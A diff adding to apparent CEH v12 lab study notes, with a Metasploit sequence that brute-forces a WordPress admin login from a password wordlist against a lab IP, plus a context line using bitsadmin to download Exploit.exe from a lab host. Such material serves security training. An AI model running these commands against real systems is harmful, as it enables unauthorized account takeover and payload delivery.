@@ -517,3 +517,23 @@ bitsadmin /transfer Exploit.exe http://10.10.1.13/share/Exploit.exe c:\Exploit.e
 ```
 
 - We can see that `Exploit.exe` is still transferred by BITSAdmin.
+
+# Hacking Web Applications
+
+## Enumerate and Hack a Web Application using Metasploit
+
+```bash
+service postgresql start
+msfconsole
+
+use auxiliary/scanner/http/wordpress_login_enum
+show options
+
+set PASS_FILE "/home/attacker/Desktop/CEHv12 Module 14 Hacking Web Applications/Wordlist/password.txt"
+set RHOSTS 10.10.1.22
+set RPORT 8080
+set TARGETURI http://10.10.1.22:8080/CEH
+set USERNAME admin
+
+run
+```
